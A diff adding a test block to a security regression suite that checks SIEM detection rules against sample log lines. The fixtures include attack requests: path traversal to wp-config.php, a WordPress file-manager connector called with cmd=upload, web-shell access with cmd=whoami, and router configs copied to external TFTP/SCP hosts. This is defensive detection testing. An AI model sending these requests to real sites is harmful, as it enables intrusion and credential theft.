@@ -25660,6 +25660,184 @@ function goCaseWords(src: string, probe: string): string[] {
   }
 }
 
+
+// ── 927. The threshold was asked for the answer it exists to compute ────────
+//
+// Four rules in this library shared one structural defect, and it is worth naming as
+// a class rather than four times as a coincidence: each is a THRESHOLD rule whose
+// pattern required the log to have ALREADY STATED the conclusion the threshold
+// computes — "volume spike", "above baseline", "high volume POST", "beaconing
+// detected". A product that can say that has done the counting itself, which is
+// exactly when a threshold is unnecessary. So each rule could fire only on records
+// that made it redundant, and on the ordinary records it was built for it fired on
+// nothing. Measured, all four reached nothing on real proxy, firewall and file-audit
+// records.
+//
+// Two were fixed to count ordinary records. Two could not be: one waited for a UEBA
+// verdict this product does not compute and no customer telemetry carries, and one —
+// beaconing — asks for INTERVAL REGULARITY, which this engine has no inter-arrival
+// analysis to measure. Its own pivots gave it away: `groupBy dst_ip, uniqueField
+// src_ip, threshold 5` is "five of our hosts talked to the same outside address",
+// which describes Microsoft Update.
+{
+  const compile927 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `927: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [];
+    for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `927: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
+      ok(isSafeRegexShape("(?i)" + cleaned),
+        `927: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
+      (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    return { pos, neg, fires: (l: string) => pos.length > 0 && pos.every((r) => r.test(l)) && !neg.some((r) => r.test(l)) };
+  };
+  const cfg = compile927("server/rules/pack06-supply-chain-third-party-risk.ts", "Network Device Config Backup Exfiltration");
+  const wp = compile927("server/rules/pack12-insider-threat-advanced.ts", "WordPress/CMS Plugin Exploitation");
+  const vol = compile927("server/rules/pack10-industry-vertical-manufacturing.ts", "Abnormal Data Access Volume by User");
+  const post = compile927("server/rules/pack08-data-discovery-classification.ts", "High Volume of HTTPS POST to Single External IP");
+
+  // THE NETWORK'S BLUEPRINT LEAVING THE BUILDING.
+  for (const [line, want, why] of [
+    ["%SYS-6-CFG_COPY: copy running-config tftp://203.0.113.9/rtr1-config by admin from vty0 (10.0.0.31)", true,
+      "a running-config copied to an external TFTP server — SNMP strings, VPN keys and ACLs in one line"],
+    ["copy running-config scp://198.51.100.7/backup.cfg vrf mgmt by admin", true,
+      "…and the same over SCP"],
+    // THE RECORD THE SECOND CONDITION IS FOR, and it runs nightly on every managed
+    // network. A rule that alerts on it is one somebody mutes in week one.
+    ["%SYS-6-CFG_COPY: copy running-config tftp://10.0.0.5/rtr1-config by backup from vty0 (10.0.0.5)", false,
+      "the nightly backup to the estate's OWN server"],
+    ["copy running-config tftp://192.168.10.4/rtr1.cfg by backup", false,
+      "…and the same on another private range"],
+    ["copy running-config tftp://172.20.5.4/rtr1.cfg by backup", false,
+      "…and inside 172.16/12, which a loose negation gets wrong"],
+    ["%SYS-5-CONFIG_I: Configured from console by admin on vty0 (10.0.0.31)", false,
+      "…and an ordinary configuration change, which copies nothing anywhere"],
+  ] as Array<[string, boolean, string]>) {
+    ok(cfg.fires(line) === want, `927: the config-exfiltration rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // THE WEBSITE BEING TAKEN APART — and the generic web rules already fire on these,
+  // which is not the same thing: their alert cannot say "update or remove a plugin",
+  // and that is the sentence a small business can act on.
+  for (const [line, want, why] of [
+    ['"GET /wp-content/plugins/file-manager/lib/php/connector.minimal.php?cmd=upload HTTP/1.1" 200 1842 "-" "python-requests/2.31"', true,
+      "a file-manager plugin reached with a cmd parameter"],
+    ['"POST /wp-admin/admin-ajax.php?action=duplicator_download&file=../../../../wp-config.php HTTP/1.1" 200 4211', true,
+      "…and the admin-ajax action endpoint walked back to wp-config.php"],
+    ['"GET /wp-content/uploads/2026/10/thumb.php?x=1 HTTP/1.1" 200 42', true,
+      "…and a PHP file served out of the uploads directory, which is where a shell lands"],
+    // THE RECORDS THE NEGATION IS FOR. The first is the commonest line in a
+    // WordPress access log.
+    ['"GET /wp-content/plugins/woocommerce/assets/css/woocommerce.css HTTP/1.1" 200 24112 "https://shop.corp.example/" "Mozilla/5.0"', false,
+      "a plugin stylesheet, which every shop serves thousands of an hour"],
+    ['"GET /wp-content/plugins/elementor/assets/js/frontend.min.js HTTP/1.1" 200 88211 "-" "Mozilla/5.0"', false,
+      "…and a plugin's JavaScript"],
+    // REWRITTEN after the mutation pass: the first version of this case
+    // (`/revslider/.../shell.php` with no query string) was held quiet by the
+    // EXPLOITATION-MARKER condition, not by the 404 exclusion, so deleting the
+    // exclusion changed nothing. This one carries the marker — `cmd=` — and is
+    // stopped only by the status, which is the point: scanners spray these all day
+    // and a 404 means they found nothing.
+    ['"GET /wp-content/plugins/file-manager/lib/php/connector.minimal.php?cmd=upload HTTP/1.1" 404 162 "-" "python-requests/2.31"', false,
+      "…and the same exploit attempt against a plugin that is NOT installed, which answered 404"],
+    // AND THE RECORD THE MARKER CONDITION IS REALLY FOR: the commonest AJAX call on
+    // any WooCommerce site. It matches the WordPress-surface condition, carries no
+    // static extension and answers 200, so only the marker keeps it quiet.
+    ['"POST /wp-admin/admin-ajax.php?action=woocommerce_get_refreshed_fragments HTTP/1.1" 200 1842 "https://shop.corp.example/cart" "Mozilla/5.0"', false,
+      "…and an ordinary WooCommerce cart refresh, which every shopper triggers on every page"],
+  ] as Array<[string, boolean, string]>) {
+    ok(wp.fires(line) === want, `927: the WordPress-plugin rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // ONE FILE READ IS WHAT A HUNDRED OF MAKES A MASS COPY.
+  for (const [line, want, why] of [
+    ['type=PATH msg=audit(1759740120.4:881): item=0 name="/srv/share/customers/row_0441.pdf" nametype=NORMAL uid=1001 auid=1001 comm="smbd"', true,
+      "one file read off a share, which is the record the counter needs a hundred of"],
+    ['[EID 4663] accessmask=0x1 object=\\\\\\\\fs1\\\\share\\\\customers\\\\row_0441.pdf user=jdoe', true,
+      "…and the Windows spelling of the same thing"],
+    // THE RECORD THE NEGATION IS FOR: the backup agent reads every file there is, so
+    // without this the finding is buried under the one process that always triggers it.
+    ['type=PATH msg=audit(1759740120.4:882): item=0 name="/srv/share/customers/row_0442.pdf" nametype=NORMAL uid=996 comm="rsync"', false,
+      "the backup agent walking the same share"],
+    ["crowdstrike falcon: file scan /srv/share/customers/row_0443.pdf result=clean", false,
+      "…and the antivirus scanning it"],
+  ] as Array<[string, boolean, string]>) {
+    ok(vol.fires(line) === want, `927: the per-user access-volume rule ${want ? "counts" : "does not count"} ${why}`);
+  }
+
+  // ONE UPLOAD IS WHAT A HUNDRED OF MAKES AN EXFILTRATION.
+  for (const [line, want, why] of [
+    ['zscaler: user=jdoe@corp.example action=Allowed url="https://files.example/upload" method=POST reqsize=2097152 dstip=198.51.100.44', true,
+      "one upload to an external host"],
+    ["squid: TCP_TUNNEL/200 8421 POST https://cdn-telemetry.example:443/upload - HIER_DIRECT/203.0.113.50", true,
+      "…and the proxy's own spelling of it"],
+    // THE RECORD THE NEGATION IS FOR, and the one the PROBE caught: a first version
+    // of this pattern also read `"POST /path HTTP/1.1"`, the shape a WEB SERVER writes
+    // for a request arriving AT us — so an inbound exploit attempt counted toward an
+    // EGRESS rule. Somebody attacking the website is not the website uploading data.
+    ['"POST /wp-admin/admin-ajax.php?action=duplicator_download&file=../../../../wp-config.php HTTP/1.1" 200 4211', false,
+      "an INBOUND POST to our own web server, which is an attack on us and not an egress"],
+    ['zscaler: user=bnorm@corp.example action=Allowed url="https://10.0.0.60/api/timesheet" method=POST reqsize=812 dstip=10.0.0.60', false,
+      "…and a POST to an application inside the estate"],
+    ["squid: TCP_MISS/200 512 GET https://files.example/download - HIER_DIRECT/198.51.100.44", false,
+      "…and a download, which is the other direction"],
+  ] as Array<[string, boolean, string]>) {
+    ok(post.fires(line) === want, `927: the outbound-POST volume rule ${want ? "counts" : "does not count"} ${why}`);
+  }
+
+  // The thresholds must STAY, because they are the detector. A pattern this broad
+  // with threshold 1 would be an alert cannon.
+  {
+    const src = read("server/rules/pack10-industry-vertical-manufacturing.ts");
+    const at = src.indexOf('name: "Abnormal Data Access Volume by User"');
+    ok(/threshold: 100, groupBy: "user"/.test(src.slice(at, at + 3000)),
+      "927: the per-user volume rule still counts to 100 per user — the pattern matches one read, so the threshold is the whole detection");
+    const src2 = read("server/rules/pack08-data-discovery-classification.ts");
+    const at2 = src2.indexOf('name: "High Volume of HTTPS POST to Single External IP"');
+    ok(/threshold: 100, groupBy: "dst_ip"/.test(src2.slice(at2, at2 + 3500)),
+      "927: …and the egress rule still counts to 100 per destination, for the same reason");
+  }
+
+  // AND A PRE-EXISTING FALSE POSITIVE THIS BATCH'S DECOY FOUND. The 404 decoy was
+  // written for the WordPress rule and caught a different critical instead: `Web Shell
+  // Upload or Access Detected` fired on `GET /wp-content/plugins/revslider/temp/
+  // update_extract/revslider/shell.php 404` a hundred times out of a hundred in the
+  // false-positive corpus. The server answered NOT FOUND — there is no shell — and
+  // scanners spray those paths at every WordPress site on the internet continuously,
+  // so this was the commonest way that rule would fire in the field and every one of
+  // them was wrong.
+  {
+    const shell = compile927("server/rules/pack02-cloud-security-rules.ts", "Web Shell Upload or Access Detected");
+    ok(shell.fires('"GET /uploads/shell.php?cmd=whoami HTTP/1.1" 200 42 "-" "curl/8.4"'),
+      "927: the web-shell rule still fires on a shell being ACCESSED, which answers 200");
+    ok(shell.fires('GET /wp-content/plugins/file-manager/lib/php/connector.minimal.php?cmd=upload 200 1842 ua="python-requests/2.31"'),
+      "927: …and on the file-manager connector reached with a cmd parameter");
+    // The exclusion had to be written against the COMPOSED message — a negation reads
+    // the trusted field, never the widened surface that includes the raw record, on
+    // purpose — so the first version, written against the access log's own
+    // `HTTP/1.1" 404 162`, matched nothing and the 404 still fired.
+    ok(!shell.fires('GET /wp-content/plugins/revslider/temp/update_extract/revslider/shell.php 404 162 ua="python-requests/2.31"'),
+      "927: …and stays quiet when the server answered 404, in the shape the PARSER composes");
+    ok(!shell.fires('"GET /uploads/shell.php HTTP/1.1" 404 162 "-" "curl/8.4"'),
+      "927: …and in the shape the access log writes");
+  }
+
+  // The two withdrawals are declared, and gone from the packs.
+  {
+    const oob = read("server/outOfBoxRules.ts");
+    const rules = stripComments(readRuleSource());
+    for (const name of ["Anomalous Data Transfer Volume for User", "Low-Volume Periodic Beaconing"]) {
+      ok(new RegExp(`"${name}":\\s*null`).test(oob),
+        `927: "${name}" is declared withdrawn, so its rows are withdrawn rather than orphaned`);
+      ok(!rules.includes(`name: "${name}"`), `927: …and "${name}" is gone from the packs`);
+    }
+  }
+}
+
 console.log("\n═══════════════════════════════════════════════════");
 console.log(`  Security regression gate: ${passed} passed, ${failed} failed`);
 console.log("═══════════════════════════════════════════════════");
